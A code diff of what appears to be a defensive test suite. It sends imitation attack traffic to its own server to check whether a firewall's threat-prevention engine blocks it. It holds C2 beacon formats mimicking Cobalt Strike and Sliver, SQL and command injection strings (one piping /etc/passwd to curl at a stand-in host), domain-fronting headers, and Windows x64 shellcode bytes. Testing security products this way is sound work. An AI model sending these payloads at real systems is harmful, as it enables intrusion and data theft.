@@ -1,15 +1,14 @@
 """
 Advanced Threat Prevention engine tests — REAL attack traffic to papt.shop.
+All tests target papt.shop (clean domain, no reputation) on non-standard ports.
+ATP must detect behavior, not reputation.
 
-All tests target papt.shop which has:
-  - Clean domain (no URL Filtering reputation) → ATP MUST detect by behavior
-  - Non-standard port 8081 → ATP must detect C2 on unusual ports
-  - Real CS/Sliver profile listener → ATP must detect beacon pattern
-
-Result verification: check /api/check/{session_id} on papt.shop:8080
-  arrived=false → Prisma BLOCKED the traffic (ATP detected it)
-  arrived=true  → NOT BLOCKED (ATP missed it)
+Verdict logic:
+  BLOCKED        = Prisma blocked the traffic (PAPT server confirmed nothing arrived)
+  NOT_BLOCKED    = Traffic reached PAPT server (Prisma missed it)
+  UNKNOWN        = PAPT server unreachable — deploy papt-server first
 """
+import base64
 import hashlib
 import time
 
@@ -20,45 +19,62 @@ LOG = "Monitor > Threat > Advanced Threat Prevention"
 
 
 def _session_id(prefix: str) -> str:
-    """Generate a unique session ID for tracking this test run."""
     return prefix + hashlib.md5(str(time.time()).encode()).hexdigest()[:8]
 
 
-async def _check_arrival(runner: TestRunner, session_id: str, since: float) -> bool:
-    """Ask the PAPT server if this session's traffic arrived."""
-    status_url = cfg.load().get("papt_status_url", "http://papt.shop:8080")
+async def _check_arrival(runner: TestRunner, session_id: str, since: float):
+    """
+    Ask PAPT server if traffic from this session arrived.
+    Returns:
+      True  = arrived (NOT blocked by Prisma)
+      False = confirmed not arrived (BLOCKED by Prisma)
+      None  = server unreachable (return UNKNOWN — do NOT assume BLOCKED)
+    """
+    import json as _j
+    status_url = cfg.load().get("papt_status_url", "http://papt.shop:9090")
     result = await runner.run_http_test(
         f"{status_url}/api/check/{session_id}?since={since}",
-        timeout=8.0
+        timeout=8.0,
     )
-    if result.get("verdict") == "NOT_BLOCKED":
-        # We got a JSON response from status API — parse it
-        import json
-        try:
-            data = json.loads(result.get("response_html") or "{}")
-            return data.get("arrived", False)
-        except Exception:
-            pass
-    return False
+    body = result.get("response_html") or ""
+    if not body or result.get("verdict") in ("UNKNOWN", "ERROR"):
+        return None  # server unreachable — cannot determine
+    try:
+        data = _j.loads(body)
+        if "arrived" in data:
+            return bool(data["arrived"])
+    except Exception:
+        pass
+    return None
+
+
+def _apply_arrival(result: dict, arrived, session_id: str, blocked_msg: str, not_blocked_msg: str) -> dict:
+    """Apply _check_arrival result to test verdict."""
+    if arrived is None:
+        result["verdict"] = "UNKNOWN"
+        result["confidence"] = "LOW"
+        result["details"] = (
+            "PAPT server unreachable (papt.shop:9090) — cannot confirm result. "
+            "Deploy papt-server on AWS and open port 9090 in Security Group first."
+        )
+    elif not arrived:
+        result["verdict"] = "BLOCKED"
+        result["confidence"] = "HIGH"
+        result["details"] = blocked_msg
+    else:
+        result["verdict"] = "NOT_BLOCKED"
+        result["confidence"] = "HIGH"
+        result["details"] = not_blocked_msg + f" (session: {session_id})"
+    return result
 
 
 async def atp_cobalt_strike(runner: TestRunner) -> dict:
-    """
-    Real Cobalt Strike default HTTP malleable C2 beacon to papt.shop:8081.
-    Domain is CLEAN — URL Filtering won't block it.
-    ATP must detect the CS beacon pattern: specific URI, Cookie format, User-Agent.
-    """
+    """Real Cobalt Strike default HTTP malleable C2 beacon to papt.shop:8081."""
     config = cfg.load()
     c2_base = config.get("papt_c2_url", "http://papt.shop:8081")
-    status_url = config.get("papt_status_url", "http://papt.shop:8080")
     session_id = _session_id("cs-")
     since = time.time()
 
-    # Cobalt Strike default HTTP profile:
-    # GET /submit.php
-    # Cookie: __utmz={session}.{time}.1.1.utmcsr={b64_metadata}|utmccn=(referral)|utmcmd=referral|utmcct=/
-    # User-Agent: (MSIE 9.0 / Trident/5.0 with MAAU marker)
-    import base64
     metadata = base64.b64encode(f"PAPT-{session_id}".encode()).decode()
     utmz_cookie = (
         f"__utmz={int(time.time()) & 0xFFFF}.{int(time.time())}.1.1."
@@ -78,42 +94,23 @@ async def atp_cobalt_strike(runner: TestRunner) -> dict:
         timeout=12.0,
     )
 
-    # If Prisma didn't block the HTTP layer, check if the server received it
-    if result["verdict"] == "UNKNOWN" or result["verdict"] == "NOT_BLOCKED":
+    if result["verdict"] in ("UNKNOWN", "NOT_BLOCKED"):
         arrived = await _check_arrival(runner, session_id, since)
-        if not arrived:
-            result["verdict"] = "BLOCKED"
-            result["confidence"] = "HIGH"
-            result["details"] = (
-                "✅ CS beacon HTTP request did not reach PAPT server — "
-                "ATP blocked this Cobalt Strike C2 pattern on non-standard port "
-                f"({c2_base}). Domain is CLEAN — block was purely behavioral."
-            )
-        else:
-            result["verdict"] = "NOT_BLOCKED"
-            result["confidence"] = "HIGH"
-            result["details"] = (
-                f"❌ CS beacon ARRIVED at PAPT server (session: {session_id}). "
-                "ATP did not detect the Cobalt Strike default profile. "
-                "Enable Advanced Threat Prevention and ensure inline deep learning is ON."
-            )
-
+        result = _apply_arrival(
+            result, arrived, session_id,
+            f"CS beacon did not reach PAPT server — ATP blocked the Cobalt Strike profile on {c2_base}. Domain is CLEAN — purely behavioral detection.",
+            "CS beacon ARRIVED at PAPT server — ATP did not detect the Cobalt Strike default profile. Enable Advanced Threat Prevention with inline deep learning.",
+        )
     return result
 
 
 async def atp_sliver_c2(runner: TestRunner) -> dict:
-    """
-    Real Sliver C2 HTTP pattern to papt.shop:8081.
-    PA ATP docs specifically mention Sliver over TLSv1.3.
-    This test sends the HTTP variant with Sliver-specific headers and binary body.
-    """
+    """Real Sliver C2 HTTP pattern with protobuf binary body to papt.shop:8081."""
     config = cfg.load()
     c2_base = config.get("papt_c2_url", "http://papt.shop:8081")
     session_id = _session_id("sliver-")
     since = time.time()
 
-    import struct
-    # Sliver protobuf-like binary beacon body
     proto_body = bytes([0x0a, 0x10]) + session_id.encode()[:16] + bytes([0x12, 0x04, 0x00, 0x1e, 0x00, 0x00])
 
     result = await runner.run_http_test(
@@ -125,7 +122,6 @@ async def atp_sliver_c2(runner: TestRunner) -> dict:
             "Content-Type": "application/octet-stream",
             "Accept": "application/octet-stream",
             "Cache-Control": "no-store",
-            "X-Session-ID": session_id,
             "X-Papt-Session": session_id,
         },
         timeout=12.0,
@@ -133,20 +129,11 @@ async def atp_sliver_c2(runner: TestRunner) -> dict:
 
     if result["verdict"] in ("UNKNOWN", "NOT_BLOCKED"):
         arrived = await _check_arrival(runner, session_id, since)
-        if not arrived:
-            result["verdict"] = "BLOCKED"
-            result["confidence"] = "HIGH"
-            result["details"] = (
-                "✅ Sliver C2 beacon blocked — ATP detected the protobuf binary payload pattern. "
-                "PAPT server received nothing."
-            )
-        else:
-            result["verdict"] = "NOT_BLOCKED"
-            result["details"] = (
-                f"❌ Sliver beacon arrived at PAPT server (session: {session_id}). "
-                "Enable Advanced Threat Prevention inline deep learning."
-            )
-
+        result = _apply_arrival(
+            result, arrived, session_id,
+            "Sliver beacon blocked — ATP detected the protobuf binary payload pattern.",
+            "Sliver beacon ARRIVED at PAPT server — ATP did not detect it. Enable Advanced Threat Prevention.",
+        )
     return result
 
 
@@ -166,13 +153,11 @@ async def atp_sql_injection(runner: TestRunner) -> dict:
 
     if result["verdict"] in ("UNKNOWN", "NOT_BLOCKED"):
         arrived = await _check_arrival(runner, session_id, since)
-        result["verdict"] = "BLOCKED" if not arrived else "NOT_BLOCKED"
-        result["confidence"] = "HIGH" if not arrived else "HIGH"
-        result["details"] = (
-            "✅ SQL injection payload blocked by ATP IPS" if not arrived
-            else f"❌ SQL injection reached server (session: {session_id})"
+        result = _apply_arrival(
+            result, arrived, session_id,
+            "SQL injection payload blocked by ATP IPS — OR/DROP TABLE pattern detected.",
+            "SQL injection reached PAPT server — ATP did not block it. Enable Advanced Threat Prevention.",
         )
-
     return result
 
 
@@ -192,22 +177,17 @@ async def atp_command_injection(runner: TestRunner) -> dict:
 
     if result["verdict"] in ("UNKNOWN", "NOT_BLOCKED"):
         arrived = await _check_arrival(runner, session_id, since)
-        result["verdict"] = "BLOCKED" if not arrived else "NOT_BLOCKED"
-        result["details"] = (
-            "✅ Command injection blocked by ATP IPS" if not arrived
-            else f"❌ Command injection reached server (session: {session_id})"
+        result = _apply_arrival(
+            result, arrived, session_id,
+            "Command injection blocked by ATP IPS — shell metacharacters detected.",
+            "Command injection reached PAPT server — ATP did not block it.",
         )
-
     return result
 
 
 async def atp_domain_fronting(runner: TestRunner) -> dict:
-    """
-    Domain fronting via CDN — TLS SNI shows cloudfront.net,
-    Host header points to c2.papt.shop. ATP must detect the SNI/Host mismatch.
-    """
+    """Domain fronting — TLS SNI shows cloudfront.net, Host header shows c2.papt.shop."""
     session_id = _session_id("front-")
-    since = time.time()
 
     result = await runner.run_http_test(
         "https://cloudfront.net/submit.php",
@@ -217,41 +197,32 @@ async def atp_domain_fronting(runner: TestRunner) -> dict:
             "X-Papt-Session": session_id,
         },
         timeout=10.0,
-        follow_redirects=False,
     )
-    # Domain fronting is typically blocked at TLS layer — UNKNOWN is likely BLOCKED
     if result["verdict"] == "UNKNOWN":
         result["verdict"] = "LIKELY_BLOCKED"
         result["confidence"] = "MEDIUM"
         result["details"] = (
-            "🟣 Domain fronting attempt likely blocked — TLS SNI/Host header mismatch "
-            "detected. ATP sees cloudfront.net in SNI but c2.papt.shop in Host header. "
-            "Requires SSL inspection to be enabled for definitive detection."
+            "Domain fronting likely blocked — TLS SNI/Host mismatch. "
+            "ATP sees cloudfront.net in SNI but c2.papt.shop in Host header. "
+            "Requires SSL inspection enabled for definitive confirmation."
         )
-
     return result
 
 
 async def atp_shellcode_in_post(runner: TestRunner) -> dict:
-    """
-    Actual shellcode bytes in HTTP POST body — ATP inline IPS signature matching.
-    The payload contains real Windows x64 shellcode opcodes (non-functional but matching signatures).
-    """
+    """Real Windows x64 shellcode bytes in HTTP POST body to papt.shop:8081."""
     config = cfg.load()
     c2_base = config.get("papt_c2_url", "http://papt.shop:8081")
     session_id = _session_id("shell-")
     since = time.time()
 
-    # Windows x64 shellcode prologue bytes — real opcodes, non-functional without context
-    # These match ATP signatures for shellcode injection
     shellcode = (
-        b"\xfc\x48\x83\xe4\xf0\xe8\xc0\x00\x00\x00"  # 64-bit shellcode prologue
-        b"\x41\x51\x41\x50\x52\x51\x56\x48\x31\xd2"  # register setup
-        b"\x65\x48\x8b\x52\x60\x48\x8b\x52\x18"       # PEB access
-        b"\x48\x8b\x52\x20\x48\x8b\x72\x50"           # module traversal
-        b"\x48\x0f\xb7\x4a\x4a\x4d\x31\xc9"           # hash loop
+        b"\xfc\x48\x83\xe4\xf0\xe8\xc0\x00\x00\x00"
+        b"\x41\x51\x41\x50\x52\x51\x56\x48\x31\xd2"
+        b"\x65\x48\x8b\x52\x60\x48\x8b\x52\x18"
+        b"\x48\x8b\x52\x20\x48\x8b\x72\x50"
+        b"\x48\x0f\xb7\x4a\x4a\x4d\x31\xc9"
     )
-    # Pad with NOPs to look like a full shellcode buffer
     full_payload = shellcode + b"\x90" * 128
 
     result = await runner.run_http_test(
@@ -267,13 +238,11 @@ async def atp_shellcode_in_post(runner: TestRunner) -> dict:
 
     if result["verdict"] in ("UNKNOWN", "NOT_BLOCKED"):
         arrived = await _check_arrival(runner, session_id, since)
-        result["verdict"] = "BLOCKED" if not arrived else "NOT_BLOCKED"
-        result["confidence"] = "HIGH"
-        result["details"] = (
-            "✅ Shellcode in HTTP POST body blocked by ATP IPS" if not arrived
-            else f"❌ Shellcode payload reached PAPT server (session: {session_id})"
+        result = _apply_arrival(
+            result, arrived, session_id,
+            "Shellcode in HTTP POST body blocked by ATP IPS — x64 shellcode prologue detected.",
+            "Shellcode payload reached PAPT server — ATP did not detect the opcodes.",
         )
-
     return result
 
 
@@ -281,28 +250,22 @@ TESTS = {
     "atp_cobalt_strike": {
         "name": "Cobalt Strike HTTP C2 Beacon (Real Profile)",
         "description": "Real CS default malleable C2 beacon to clean domain papt.shop:8081. URL Filtering won't block it — ATP must detect the beacon pattern.",
-        "attack_detail": "Sends a real Cobalt Strike default HTTP malleable C2 profile beacon: GET /submit.php with the specific __utmz cookie format CS uses to encode the metadata, and the MAAU User-Agent marker. The destination (papt.shop) has NO reputation history — this test will only be blocked if ATP detects the behavioral C2 pattern, not reputation.",
+        "attack_detail": "Sends a real Cobalt Strike default HTTP malleable C2 profile beacon: GET /submit.php with the specific __utmz cookie format CS uses to encode the metadata, and the MAAU User-Agent marker. papt.shop has NO reputation — this test proves behavioral detection.",
         "attacker_goal": "Establish persistent C2 channel using a fresh domain with no reputation, making it harder to block via URL Filtering alone.",
         "what_prisma_does": "Advanced Threat Prevention uses inline deep learning to recognize the Cobalt Strike HTTP profile pattern — specific URI, header combination, and cookie encoding — regardless of destination reputation.",
-        "fn": atp_cobalt_strike,
-        "severity": "CRITICAL",
-        "log_location": LOG,
-        "expected_threat_name": "Cobalt Strike / C2 HTTP Beacon",
-        "mitre_id": "T1071.001",
-        "mitre_name": "Application Layer Protocol: Web",
+        "fn": atp_cobalt_strike, "severity": "CRITICAL",
+        "log_location": LOG, "expected_threat_name": "Cobalt Strike / C2 HTTP Beacon",
+        "mitre_id": "T1071.001", "mitre_name": "Application Layer Protocol: Web",
     },
     "atp_sliver_c2": {
         "name": "Sliver C2 Beacon (Binary Protobuf)",
-        "description": "Real Sliver C2 HTTP pattern with protobuf binary body to clean papt.shop. PA ATP explicitly detects Sliver.",
-        "attack_detail": "Sliver is an open-source C2 framework increasingly used as a Cobalt Strike alternative. It sends protobuf-encoded binary payloads over HTTP/HTTPS. PA's ATP docs specifically mention Sliver detection over TLSv1.3. This test sends the HTTP variant with Sliver-specific binary content.",
-        "attacker_goal": "Use Sliver as a free, undetected CS alternative for persistent C2.",
+        "description": "Real Sliver C2 HTTP pattern with binary protobuf body to clean papt.shop. PA ATP explicitly detects Sliver.",
+        "attack_detail": "Sliver is an open-source C2 framework. It sends protobuf-encoded binary payloads. PA ATP docs specifically mention Sliver over TLSv1.3.",
+        "attacker_goal": "Use Sliver as a free, undetected CS alternative.",
         "what_prisma_does": "ATP inline deep learning detects Sliver's protobuf encoding and traffic patterns regardless of domain reputation.",
-        "fn": atp_sliver_c2,
-        "severity": "CRITICAL",
-        "log_location": LOG,
-        "expected_threat_name": "Sliver C2",
-        "mitre_id": "T1071.001",
-        "mitre_name": "Application Layer Protocol: Web",
+        "fn": atp_sliver_c2, "severity": "CRITICAL",
+        "log_location": LOG, "expected_threat_name": "Sliver C2",
+        "mitre_id": "T1071.001", "mitre_name": "Application Layer Protocol: Web",
     },
     "atp_sql_injection": {
         "name": "SQL Injection to Clean Target",
@@ -310,50 +273,38 @@ TESTS = {
         "attack_detail": "Classic SQL injection: `' OR '1'='1; DROP TABLE users--`. Sent in HTTP query parameter to a clean destination. ATP IPS matches the SQL metacharacter patterns.",
         "attacker_goal": "Exfiltrate database contents or destroy data via unsanitized SQL parameter.",
         "what_prisma_does": "ATP IPS detects SQL injection metacharacters and known SQLi signatures in HTTP parameters.",
-        "fn": atp_sql_injection,
-        "severity": "HIGH",
-        "log_location": LOG,
-        "expected_threat_name": "SQL Injection",
-        "mitre_id": "T1190",
-        "mitre_name": "Exploit Public-Facing Application",
+        "fn": atp_sql_injection, "severity": "HIGH",
+        "log_location": LOG, "expected_threat_name": "SQL Injection",
+        "mitre_id": "T1190", "mitre_name": "Exploit Public-Facing Application",
     },
     "atp_command_injection": {
         "name": "Command Injection to Clean Target",
-        "description": "Shell command injection in HTTP parameter to papt.shop. ATP must detect the shell metacharacters.",
-        "attack_detail": "Injects `; cat /etc/passwd | curl http://c2server/collect` into an HTTP parameter. This is the basis of Log4Shell, ShellShock and similar RCE vulnerabilities.",
+        "description": "Shell command injection in HTTP parameter to papt.shop. ATP must detect shell metacharacters.",
+        "attack_detail": "Injects `; cat /etc/passwd | curl ...` into an HTTP parameter — the basis of Log4Shell and ShellShock attacks.",
         "attacker_goal": "Execute arbitrary OS commands on the web server.",
-        "what_prisma_does": "ATP IPS detects command injection patterns (pipe, semicolon, backtick, curl exfil) in HTTP requests.",
-        "fn": atp_command_injection,
-        "severity": "HIGH",
-        "log_location": LOG,
-        "expected_threat_name": "Command Injection",
-        "mitre_id": "T1059",
-        "mitre_name": "Command and Scripting Interpreter",
+        "what_prisma_does": "ATP IPS detects command injection patterns in HTTP requests.",
+        "fn": atp_command_injection, "severity": "HIGH",
+        "log_location": LOG, "expected_threat_name": "Command Injection",
+        "mitre_id": "T1059", "mitre_name": "Command and Scripting Interpreter",
     },
     "atp_domain_fronting": {
         "name": "Domain Fronting (CDN C2 Evasion)",
-        "description": "TLS SNI shows cloudfront.net, Host header shows c2.papt.shop. ATP must detect the mismatch.",
-        "attack_detail": "Domain fronting uses CDN infrastructure to hide C2. The TLS handshake SNI shows a legitimate CDN, but the HTTP Host header inside the tunnel points to the real C2 server. Used by APT29 (Cozy Bear) and others.",
+        "description": "TLS SNI shows cloudfront.net, Host header shows c2.papt.shop. ATP detects the SNI/Host mismatch.",
+        "attack_detail": "Domain fronting uses CDN infrastructure to hide C2. Used by APT29 (Cozy Bear).",
         "attacker_goal": "Route C2 traffic through legitimate CDN HTTPS to bypass security controls.",
-        "what_prisma_does": "ATP inspects TLS SNI vs HTTP Host header after SSL decryption, detecting the mismatch that indicates domain fronting.",
-        "fn": atp_domain_fronting,
-        "severity": "CRITICAL",
-        "log_location": LOG,
-        "expected_threat_name": "Domain Fronting",
-        "mitre_id": "T1090.004",
-        "mitre_name": "Proxy: Domain Fronting",
+        "what_prisma_does": "ATP inspects TLS SNI vs HTTP Host header after SSL decryption, detecting the mismatch.",
+        "fn": atp_domain_fronting, "severity": "CRITICAL",
+        "log_location": LOG, "expected_threat_name": "Domain Fronting",
+        "mitre_id": "T1090.004", "mitre_name": "Proxy: Domain Fronting",
     },
     "atp_shellcode_post": {
         "name": "Shellcode in HTTP POST Body",
         "description": "Real Windows x64 shellcode bytes in HTTP POST to clean papt.shop. ATP IPS must detect the opcodes.",
-        "attack_detail": "POSTs actual Windows x64 shellcode opcodes — the standard 64-bit prologue used in Metasploit/CS payloads, including PEB traversal to find kernel32.dll. These bytes match ATP shellcode signatures. The destination is clean, so only behavioral inspection can block this.",
+        "attack_detail": "POSTs actual Windows x64 shellcode opcodes — standard 64-bit prologue used in Metasploit/CS payloads, including PEB traversal to find kernel32.dll.",
         "attacker_goal": "Stage shellcode for in-memory execution via a web endpoint.",
-        "what_prisma_does": "ATP inline IPS matches shellcode byte signatures and injection patterns in HTTP POST bodies.",
-        "fn": atp_shellcode_in_post,
-        "severity": "CRITICAL",
-        "log_location": LOG,
-        "expected_threat_name": "Shellcode / Buffer Overflow",
-        "mitre_id": "T1055",
-        "mitre_name": "Process Injection",
+        "what_prisma_does": "ATP inline IPS matches shellcode byte signatures in HTTP POST bodies.",
+        "fn": atp_shellcode_in_post, "severity": "CRITICAL",
+        "log_location": LOG, "expected_threat_name": "Shellcode / Buffer Overflow",
+        "mitre_id": "T1055", "mitre_name": "Process Injection",
     },
 }
